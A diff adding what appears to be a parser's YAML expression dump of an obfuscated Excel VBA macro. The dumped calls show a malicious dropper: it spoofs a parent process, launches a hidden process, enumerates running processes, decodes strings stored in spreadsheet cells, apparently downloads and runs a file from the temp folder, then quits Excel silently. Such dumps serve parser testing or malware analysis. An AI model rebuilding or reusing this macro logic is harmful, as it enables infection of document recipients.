+                          value: '3'
+  - line: 277
+    context: assignment.target
+    expression:
+      source: fgt
+      kind:
+        type: identifier
+        name: fgt
+  - line: 277
+    context: assignment.value
+    expression:
+      source: Yellomos(&H1F0FFF, 0, muj)
+      kind:
+        type: call
+        callee:
+          source: Yellomos
+          kind:
+            type: identifier
+            name: Yellomos
+        args:
+        - name: null
+          value:
+            source: '&H1F0FFF'
+            kind:
+              type: literal
+              literal: number
+              value: '&H1F0FFF'
+        - name: null
+          value:
+            source: '0'
+            kind:
+              type: literal
+              literal: number
+              value: '0'
+        - name: null
+          value:
+            source: muj
+            kind:
+              type: identifier
+              name: muj
+  - line: 279
+    context: assignment.target
+    expression:
+      source: ribbo
+      kind:
+        type: identifier
+        name: ribbo
+  - line: 279
+    context: assignment.value
+    expression:
+      source: Tremious(aza.lpAttributelist, 0, &H20000, fgt, Len(fgt), ByVal 0&, ByVal 0&)
+      kind:
+        type: call
+        callee:
+          source: Tremious
+          kind:
+            type: identifier
+            name: Tremious
+        args:
+        - name: null
+          value:
+            source: aza.lpAttributelist
+            kind:
+              type: member
+              target:
+                source: aza
+                kind:
+                  type: identifier
+                  name: aza
+              member: lpAttributelist
+        - name: null
+          value:
+            source: '0'
+            kind:
+              type: literal
+              literal: number
+              value: '0'
+        - name: null
+          value:
+            source: '&H20000'
+            kind:
+              type: literal
+              literal: number
+              value: '&H20000'
+        - name: null
+          value:
+            source: fgt
+            kind:
+              type: identifier
+              name: fgt
+        - name: null
+          value:
+            source: Len(fgt)
+            kind:
+              type: call
+              callee:
+                source: Len
+                kind:
+                  type: identifier
+                  name: Len
+              args:
+              - name: null
+                value:
+                  source: fgt
+                  kind:
+                    type: identifier
+                    name: fgt
+        - name: null
+          value:
+            source: ByVal 0&
+            kind:
+              type: by_val
+              expression:
+                source: 0&
+                kind:
+                  type: literal
+                  literal: number
+                  value: 0&
+        - name: null
+          value:
+            source: ByVal 0&
+            kind:
+              type: by_val
+              expression:
+                source: 0&
+                kind:
+                  type: literal
+                  literal: number
+                  value: 0&
+  - line: 281
+    context: assignment.target
+    expression:
+      source: aza.STARTUPINFO.cb
+      kind:
+        type: member
+        target:
+          source: aza.STARTUPINFO
+          kind:
+            type: member
+            target:
+              source: aza
+              kind:
+                type: identifier
+                name: aza
+            member: STARTUPINFO
+        member: cb
+  - line: 281
+    context: assignment.value
+    expression:
+      source: LenB(aza)
+      kind:
+        type: call
+        callee:
+          source: LenB
+          kind:
+            type: identifier
+            name: LenB
+        args:
+        - name: null
+          value:
+            source: aza
+            kind:
+              type: identifier
+              name: aza
+  - line: 281
+    context: assignment.target
+    expression:
+      source: aza.STARTUPINFO.dwFlags
+      kind:
+        type: member
+        target:
+          source: aza.STARTUPINFO
+          kind:
+            type: member
+            target:
+              source: aza
+              kind:
+                type: identifier
+                name: aza
+            member: STARTUPINFO
+        member: dwFlags
+  - line: 281
+    context: assignment.value
+    expression:
+      source: '1'
+      kind:
+        type: literal
+        literal: number
+        value: '1'
+  - line: 282
+    context: assignment.target
+    expression:
+      source: aza.STARTUPINFO.wShowWindow
+      kind:
+        type: member
+        target:
+          source: aza.STARTUPINFO
+          kind:
+            type: member
+            target:
+              source: aza
+              kind:
+                type: identifier
+                name: aza
+            member: STARTUPINFO
+        member: wShowWindow
+  - line: 282
+    context: assignment.value
+    expression:
+      source: '&H0&'
+      kind:
+        type: literal
+        literal: number
+        value: '&H0&'
+  - line: 283
+    context: assignment.target
+    expression:
+      source: ribbo
+      kind:
+        type: identifier
+        name: ribbo
+  - line: 283
+    context: assignment.value
+    expression:
+      source: PintoFonto(sNull, WT, ByVal 0&, ByVal 0&, 1&, &H80000 Or &H10, ByVal 0&, sNull, VarPtr(aza), eed)
+      kind:
+        type: call
+        callee:
+          source: PintoFonto
+          kind:
+            type: identifier
+            name: PintoFonto
+        args:
+        - name: null
+          value:
+            source: sNull
+            kind:
+              type: identifier
+              name: sNull
+        - name: null
+          value:
+            source: WT
+            kind:
+              type: identifier
+              name: WT
+        - name: null
+          value:
+            source: ByVal 0&
+            kind:
+              type: by_val
+              expression:
+                source: 0&
+                kind:
+                  type: literal
+                  literal: number
+                  value: 0&
+        - name: null
+          value:
+            source: ByVal 0&
+            kind:
+              type: by_val
+              expression:
+                source: 0&
+                kind:
+                  type: literal
+                  literal: number
+                  value: 0&
+        - name: null
+          value:
+            source: 1&
+            kind:
+              type: literal
+              literal: number
+              value: 1&
+        - name: null
+          value:
+            source: '&H80000 Or &H10'
+            kind:
+              type: binary
+              operator: Or
+              left:
+                source: '&H80000'
+                kind:
+                  type: literal
+                  literal: number
+                  value: '&H80000'
+              right:
+                source: '&H10'
+                kind:
+                  type: literal
+                  literal: number
+                  value: '&H10'
+        - name: null
+          value:
+            source: ByVal 0&
+            kind:
+              type: by_val
+              expression:
+                source: 0&
+                kind:
+                  type: literal
+                  literal: number
+                  value: 0&
+        - name: null
+          value:
+            source: sNull
+            kind:
+              type: identifier
+              name: sNull
+        - name: null
+          value:
+            source: VarPtr(aza)
+            kind:
+              type: call
+              callee:
+                source: VarPtr
+                kind:
+                  type: identifier
+                  name: VarPtr
+              args:
+              - name: null
+                value:
+                  source: aza
+                  kind:
+                    type: identifier
+                    name: aza
+        - name: null
+          value:
+            source: eed
+            kind:
+              type: identifier
+              name: eed
+  - line: 293
+    context: assignment.target
+    expression:
+      source: seFV
+      kind:
+        type: identifier
+        name: seFV
+  - line: 293
+    context: assignment.value
+    expression:
+      source: '2'
+      kind:
+        type: literal
+        literal: number
+        value: '2'
+  - line: 294
+    context: assignment.target
+    expression:
+      source: tggy
+      kind:
+        type: identifier
+        name: tggy
+  - line: 294
+    context: assignment.value
+    expression:
+      source: CreateObject("Scripting.FileSystemObject")
+      kind:
+        type: call
+        callee:
+          source: CreateObject
+          kind:
+            type: identifier
+            name: CreateObject
+        args:
+        - name: null
+          value:
+            source: '"Scripting.FileSystemObject"'
+            kind:
+              type: literal
+              literal: string
+              value: Scripting.FileSystemObject
+  - line: 295
+    context: assignment.target
+    expression:
+      source: FnUios
+      kind:
+        type: identifier
+        name: FnUios
+  - line: 295
+    context: assignment.value
+    expression:
+      source: tggy.GetSpecialFolder(0 + seFV)
+      kind:
+        type: call
+        callee:
+          source: tggy.GetSpecialFolder
+          kind:
+            type: member
+            target:
+              source: tggy
+              kind:
+                type: identifier
+                name: tggy
+            member: GetSpecialFolder
+        args:
+        - name: null
+          value:
+            source: 0 + seFV
+            kind:
+              type: binary
+              operator: +
+              left:
+                source: '0'
+                kind:
+                  type: literal
+                  literal: number
+                  value: '0'
+              right:
+                source: seFV
+                kind:
+                  type: identifier
+                  name: seFV
+  - line: 296
+    context: assignment.target
+    expression:
+      source: FnUios
+      kind:
+        type: identifier
+        name: FnUios
+  - line: 296
+    context: assignment.value
+    expression:
+      source: FnUios & "\" & Abs(Application.WindowState) & "."
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: FnUios & "\" & Abs(Application.WindowState)
+          kind:
+            type: binary
+            operator: '&'
+            left:
+              source: FnUios & "\"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: FnUios
+                  kind:
+                    type: identifier
+                    name: FnUios
+                right:
+                  source: '"\"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: \
+            right:
+              source: Abs(Application.WindowState)
+              kind:
+                type: call
+                callee:
+                  source: Abs
+                  kind:
+                    type: identifier
+                    name: Abs
+                args:
+                - name: null
+                  value:
+                    source: Application.WindowState
+                    kind:
+                      type: member
+                      target:
+                        source: Application
+                        kind:
+                          type: identifier
+                          name: Application
+                      member: WindowState
+        right:
+          source: '"."'
+          kind:
+            type: literal
+            literal: string
+            value: .
+  - line: 302
+    context: assignment.target
+    expression:
+      source: lokji.dwSize
+      kind:
+        type: member
+        target:
+          source: lokji
+          kind:
+            type: identifier
+            name: lokji
+        member: dwSize
+  - line: 302
+    context: assignment.value
+    expression:
+      source: Len(lokji)
+      kind:
+        type: call
+        callee:
+          source: Len
+          kind:
+            type: identifier
+            name: Len
+        args:
+        - name: null
+          value:
+            source: lokji
+            kind:
+              type: identifier
+              name: lokji
+  - line: 308
+    context: assignment.target
+    expression:
+      source: apmio
+      kind:
+        type: identifier
+        name: apmio
+  - line: 308
+    context: assignment.value
+    expression:
+      source: Miuuures(&H2, ByVal 0&)
+      kind:
+        type: call
+        callee:
+          source: Miuuures
+          kind:
+            type: identifier
+            name: Miuuures
+        args:
+        - name: null
+          value:
+            source: '&H2'
+            kind:
+              type: literal
+              literal: number
+              value: '&H2'
+        - name: null
+          value:
+            source: ByVal 0&
+            kind:
+              type: by_val
+              expression:
+                source: 0&
+                kind:
+                  type: literal
+                  literal: number
+                  value: 0&
+  - line: 309
+    context: assignment.target
+    expression:
+      source: siblec
+      kind:
+        type: identifier
+        name: siblec
+  - line: 309
+    context: assignment.value
+    expression:
+      source: Famifigi(apmio, lokji)
+      kind:
+        type: call
+        callee:
+          source: Famifigi
+          kind:
+            type: identifier
+            name: Famifigi
+        args:
+        - name: null
+          value:
+            source: apmio
+            kind:
+              type: identifier
+              name: apmio
+        - name: null
+          value:
+            source: lokji
+            kind:
+              type: identifier
+              name: lokji
+  - line: 311
+    context: do.end
+    expression:
+      source: siblec
+      kind:
+        type: identifier
+        name: siblec
+  - line: 312
+    context: assignment.target
+    expression:
+      source: gji
+      kind:
+        type: identifier
+        name: gji
+  - line: 312
+    context: assignment.value
+    expression:
+      source: lokji.szExeFile
+      kind:
+        type: member
+        target:
+          source: lokji
+          kind:
+            type: identifier
+            name: lokji
+        member: szExeFile
+  - line: 312
+    context: assignment.target
+    expression:
+      source: kjio
+      kind:
+        type: identifier
+        name: kjio
+  - line: 312
+    context: assignment.value
+    expression:
+      source: Len(xds)
+      kind:
+        type: call
+        callee:
+          source: Len
+          kind:
+            type: identifier
+            name: Len
+        args:
+        - name: null
+          value:
+            source: xds
+            kind:
+              type: identifier
+              name: xds
+  - line: 313
+    context: if.condition
+    expression:
+      source: '"" & miYY("" & gji, 0 + kjio) = LCase(xds)'
+      kind:
+        type: binary
+        operator: =
+        left:
+          source: '"" & miYY("" & gji, 0 + kjio)'
+          kind:
+            type: binary
+            operator: '&'
+            left:
+              source: '""'
+              kind:
+                type: literal
+                literal: string
+                value: ''
+            right:
+              source: miYY("" & gji, 0 + kjio)
+              kind:
+                type: call
+                callee:
+                  source: miYY
+                  kind:
+                    type: identifier
+                    name: miYY
+                args:
+                - name: null
+                  value:
+                    source: '"" & gji'
+                    kind:
+                      type: binary
+                      operator: '&'
+                      left:
+                        source: '""'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: ''
+                      right:
+                        source: gji
+                        kind:
+                          type: identifier
+                          name: gji
+                - name: null
+                  value:
+                    source: 0 + kjio
+                    kind:
+                      type: binary
+                      operator: +
+                      left:
+                        source: '0'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '0'
+                      right:
+                        source: kjio
+                        kind:
+                          type: identifier
+                          name: kjio
+        right:
+          source: LCase(xds)
+          kind:
+            type: call
+            callee:
+              source: LCase
+              kind:
+                type: identifier
+                name: LCase
+            args:
+            - name: null
+              value:
+                source: xds
+                kind:
+                  type: identifier
+                  name: xds
+  - line: 314
+    context: assignment.target
+    expression:
+      source: Ujgkiow
+      kind:
+        type: identifier
+        name: Ujgkiow
+  - line: 314
+    context: assignment.value
+    expression:
+      source: lokji.th32ProcessID
+      kind:
+        type: member
+        target:
+          source: lokji
+          kind:
+            type: identifier
+            name: lokji
+        member: th32ProcessID
+  - line: 315
+    context: assignment.target
+    expression:
+      source: siblec
+      kind:
+        type: identifier
+        name: siblec
+  - line: 315
+    context: assignment.value
+    expression:
+      source: '0'
+      kind:
+        type: literal
+        literal: number
+        value: '0'
+  - line: 317
+    context: assignment.target
+    expression:
+      source: siblec
+      kind:
+        type: identifier
+        name: siblec
+  - line: 317
+    context: assignment.value
+    expression:
+      source: DEsformio(apmio, lokji)
+      kind:
+        type: call
+        callee:
+          source: DEsformio
+          kind:
+            type: identifier
+            name: DEsformio
+        args:
+        - name: null
+          value:
+            source: apmio
+            kind:
+              type: identifier
+              name: apmio
+        - name: null
+          value:
+            source: lokji
+            kind:
+              type: identifier
+              name: lokji
+  - line: 322
+    context: assignment.target
+    expression:
+      source: henTi
+      kind:
+        type: identifier
+        name: henTi
+  - line: 322
+    context: assignment.value
+    expression:
+      source: NimKioDios(0, HteRommen(2), FnUios, msoPictureTypePNG, msoSegmentLine)
+      kind:
+        type: call
+        callee:
+          source: NimKioDios
+          kind:
+            type: identifier
+            name: NimKioDios
+        args:
+        - name: null
+          value:
+            source: '0'
+            kind:
+              type: literal
+              literal: number
+              value: '0'
+        - name: null
+          value:
+            source: HteRommen(2)
+            kind:
+              type: call
+              callee:
+                source: HteRommen
+                kind:
+                  type: identifier
+                  name: HteRommen
+              args:
+              - name: null
+                value:
+                  source: '2'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '2'
+        - name: null
+          value:
+            source: FnUios
+            kind:
+              type: identifier
+              name: FnUios
+        - name: null
+          value:
+            source: msoPictureTypePNG
+            kind:
+              type: identifier
+              name: msoPictureTypePNG
+        - name: null
+          value:
+            source: msoSegmentLine
+            kind:
+              type: identifier
+              name: msoSegmentLine
+  - line: 323
+    context: assignment.target
+    expression:
+      source: Zlivers
+      kind:
+        type: identifier
+        name: Zlivers
+  - line: 323
+    context: assignment.value
+    expression:
+      source: eRivooH(HteRommen(1) & FnUios)
+      kind:
+        type: call
+        callee:
+          source: eRivooH
+          kind:
+            type: identifier
+            name: eRivooH
+        args:
+        - name: null
+          value:
+            source: HteRommen(1) & FnUios
+            kind:
+              type: binary
+              operator: '&'
+              left:
+                source: HteRommen(1)
+                kind:
+                  type: call
+                  callee:
+                    source: HteRommen
+                    kind:
+                      type: identifier
+                      name: HteRommen
+                  args:
+                  - name: null
+                    value:
+                      source: '1'
+                      kind:
+                        type: literal
+                        literal: number
+                        value: '1'
+              right:
+                source: FnUios
+                kind:
+                  type: identifier
+                  name: FnUios
+  - line: 323
+    context: assignment.target
+    expression:
+      source: Workbooks.Application.DisplayAlerts
+      kind:
+        type: member
+        target:
+          source: Workbooks.Application
+          kind:
+            type: member
+            target:
+              source: Workbooks
+              kind:
+                type: identifier
+                name: Workbooks
+            member: Application
+        member: DisplayAlerts
+  - line: 323
+    context: assignment.value
+    expression:
+      source: 'False'
+      kind:
+        type: literal
+        literal: boolean
+        value: 'False'
+  - line: 323
+    context: call.callee
+    expression:
+      source: Application.Quit
+      kind:
+        type: member
+        target:
+          source: Application
+          kind:
+            type: identifier
+            name: Application
+        member: Quit
+  - line: 326
+    context: assignment.target
+    expression:
+      source: gvineus
+      kind:
+        type: identifier
+        name: gvineus
+  - line: 326
+    context: assignment.value
+    expression:
+      source: Cells(nj, ko)
+      kind:
+        type: call
+        callee:
+          source: Cells
+          kind:
+            type: identifier
+            name: Cells
+        args:
+        - name: null
+          value:
+            source: nj
+            kind:
+              type: identifier
+              name: nj
+        - name: null
+          value:
+            source: ko
+            kind:
+              type: identifier
+              name: ko
+  - line: 329
+    context: assignment.target
+    expression:
+      source: miYY
+      kind:
+        type: identifier
+        name: miYY
+  - line: 329
+    context: assignment.value
+    expression:
+      source: Left(fr, okh)
+      kind:
+        type: call
+        callee:
+          source: Left
+          kind:
+            type: identifier
+            name: Left
+        args:
+        - name: null
+          value:
+            source: fr
+            kind:
+              type: identifier
+              name: fr
+        - name: null
+          value:
+            source: okh
+            kind:
+              type: identifier
+              name: okh
+  - line: 333
+    context: for.start
+    expression:
+      source: '301'
+      kind:
+        type: literal
+        literal: number
+        value: '301'
+  - line: 333
+    context: for.end
+    expression:
+      source: '324'
+      kind:
+        type: literal
+        literal: number
+        value: '324'
+  - line: 334
+    context: assignment.target
+    expression:
+      source: cfrt
+      kind:
+        type: identifier
+        name: cfrt
+  - line: 334
+    context: assignment.value
+    expression:
+      source: '4'
+      kind:
+        type: literal
+        literal: number
+        value: '4'
+  - line: 335
+    context: assignment.target
+    expression:
+      source: k
+      kind:
+        type: identifier
+        name: k
+  - line: 335
+    context: assignment.value
+    expression:
+      source: '"" & gvineus(0 + ve, cfrt - 1)'
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: '""'
+          kind:
+            type: literal
+            literal: string
+            value: ''
+        right:
+          source: gvineus(0 + ve, cfrt - 1)
+          kind:
+            type: call
+            callee:
+              source: gvineus
+              kind:
+                type: identifier
+                name: gvineus
+            args:
+            - name: null
+              value:
+                source: 0 + ve
+                kind:
+                  type: binary
+                  operator: +
+                  left:
+                    source: '0'
+                    kind:
+                      type: literal
+                      literal: number
+                      value: '0'
+                  right:
+                    source: ve
+                    kind:
+                      type: identifier
+                      name: ve
+            - name: null
+              value:
+                source: cfrt - 1
+                kind:
+                  type: binary
+                  operator: '-'
+                  left:
+                    source: cfrt
+                    kind:
+                      type: identifier
+                      name: cfrt
+                  right:
+                    source: '1'
+                    kind:
+                      type: literal
+                      literal: number
+                      value: '1'
+  - line: 335
+    context: assignment.target
+    expression:
+      source: u
+      kind:
+        type: identifier
+        name: u
+  - line: 335
+    context: assignment.value
+    expression:
+      source: '"" & gvineus(0 + ve, cfrt + 0)'
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: '""'
+          kind:
+            type: literal
+            literal: string
+            value: ''
+        right:
+          source: gvineus(0 + ve, cfrt + 0)
+          kind:
+            type: call
+            callee:
+              source: gvineus
+              kind:
+                type: identifier
+                name: gvineus
+            args:
+            - name: null
+              value:
+                source: 0 + ve
+                kind:
+                  type: binary
+                  operator: +
+                  left:
+                    source: '0'
+                    kind:
+                      type: literal
+                      literal: number
+                      value: '0'
+                  right:
+                    source: ve
+                    kind:
+                      type: identifier
+                      name: ve
+            - name: null
+              value:
+                source: cfrt + 0
+                kind:
+                  type: binary
+                  operator: +
+                  left:
+                    source: cfrt
+                    kind:
+                      type: identifier
+                      name: cfrt
+                  right:
+                    source: '0'
+                    kind:
+                      type: literal
+                      literal: number
+                      value: '0'
+  - line: 337
+    context: assignment.target
+    expression:
+      source: ze
+      kind:
+        type: identifier
+        name: ze
+  - line: 337
+    context: assignment.value
+    expression:
+      source: ze & Mid(k, u + 1, 2)
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: ze
+          kind:
+            type: identifier
+            name: ze
+        right:
+          source: Mid(k, u + 1, 2)
+          kind:
+            type: call
+            callee:
+              source: Mid
+              kind:
+                type: identifier
+                name: Mid
+            args:
+            - name: null
+              value:
+                source: k
+                kind:
+                  type: identifier
+                  name: k
+            - name: null
+              value:
+                source: u + 1
+                kind:
+                  type: binary
+                  operator: +
+                  left:
+                    source: u
+                    kind:
+                      type: identifier
+                      name: u
+                  right:
+                    source: '1'
+                    kind:
+                      type: literal
+                      literal: number
+                      value: '1'
+            - name: null
+              value:
+                source: '2'
+                kind:
+                  type: literal
+                  literal: number
+                  value: '2'
+  - line: 338
+    context: if_single.condition
+    expression:
+      source: ve = 306
+      kind:
+        type: binary
+        operator: =
+        left:
+          source: ve
+          kind:
+            type: identifier
+            name: ve
+        right:
+          source: '306'
+          kind:
+            type: literal
+            literal: number
+            value: '306'
+  - line: 338
+    context: assignment.target
+    expression:
+      source: mo
+      kind:
+        type: identifier
+        name: mo
+  - line: 338
+    context: assignment.value
+    expression:
+      source: ze
+      kind:
+        type: identifier
+        name: ze
+  - line: 338
+    context: assignment.target
+    expression:
+      source: ze
+      kind:
+        type: identifier
+        name: ze
+  - line: 338
+    context: assignment.value
+    expression:
+      source: '""'
+      kind:
+        type: literal
+        literal: string
+        value: ''
+  - line: 339
+    context: if_single.condition
+    expression:
+      source: ve = 318
+      kind:
+        type: binary
+        operator: =
+        left:
+          source: ve
+          kind:
+            type: identifier
+            name: ve
+        right:
+          source: '318'
+          kind:
+            type: literal
+            literal: number
+            value: '318'
+  - line: 339
+    context: assignment.target
+    expression:
+      source: ki
+      kind:
+        type: identifier
+        name: ki
+  - line: 339
+    context: assignment.value
+    expression:
+      source: ze
+      kind:
+        type: identifier
+        name: ze
+  - line: 339
+    context: assignment.target
+    expression:
+      source: ze
+      kind:
+        type: identifier
+        name: ze
+  - line: 339
+    context: assignment.value
+    expression:
+      source: '""'
+      kind:
+        type: literal
+        literal: string
+        value: ''
+  - line: 341
+    context: assignment.target
+    expression:
+      source: dmiu(1)
+      kind:
+        type: call
+        callee:
+          source: dmiu
+          kind:
+            type: identifier
+            name: dmiu
+        args:
+        - name: null
+          value:
+            source: '1'
+            kind:
+              type: literal
+              literal: number
+              value: '1'
+  - line: 341
+    context: assignment.value
+    expression:
+      source: mo
+      kind:
+        type: identifier
+        name: mo
+  - line: 341
+    context: assignment.target
+    expression:
+      source: dmiu(2)
+      kind:
+        type: call
+        callee:
+          source: dmiu
+          kind:
+            type: identifier
+            name: dmiu
+        args:
+        - name: null
+          value:
+            source: '2'
+            kind:
+              type: literal
+              literal: number
+              value: '2'
+  - line: 341
+    context: assignment.value
+    expression:
+      source: Left(ki, Len(ki) - 1)
+      kind:
+        type: call
+        callee:
+          source: Left
+          kind:
+            type: identifier
+            name: Left
+        args:
+        - name: null
+          value:
+            source: ki
+            kind:
+              type: identifier
+              name: ki
+        - name: null
+          value:
+            source: Len(ki) - 1
+            kind:
+              type: binary
+              operator: '-'
+              left:
+                source: Len(ki)
+                kind:
+                  type: call
+                  callee:
+                    source: Len
+                    kind:
+                      type: identifier
+                      name: Len
+                  args:
+                  - name: null
+                    value:
+                      source: ki
+                      kind:
+                        type: identifier
+                        name: ki
+              right:
+                source: '1'
+                kind:
+                  type: literal
+                  literal: number
+                  value: '1'
+  - line: 341
+    context: assignment.target
+    expression:
+      source: dmiu(3)
+      kind:
+        type: call
+        callee:
+          source: dmiu
+          kind:
+            type: identifier
+            name: dmiu
+        args:
+        - name: null
+          value:
+            source: '3'
+            kind:
+              type: literal
+              literal: number
+              value: '3'
+  - line: 341
+    context: assignment.value
+    expression:
+      source: '"e" & ze'
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: '"e"'
+          kind:
+            type: literal
+            literal: string
+            value: e
+        right:
+          source: ze
+          kind:
+            type: identifier
+            name: ze
+  - line: 342
+    context: assignment.target
+    expression:
+      source: HteRommen
+      kind:
+        type: identifier
+        name: HteRommen
+  - line: 342
+    context: assignment.value
+    expression:
+      source: dmiu
+      kind:
+        type: identifier
+        name: dmiu
+- path: scripts/xl/vbaProject.bin/Questa_cartella_di_lavoro.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Questa_cartella_di_lavoro"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"0{00020819-0000-0000-C000-000000000046}"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'True'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'False'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    diagnostics: []
+  expressions: []
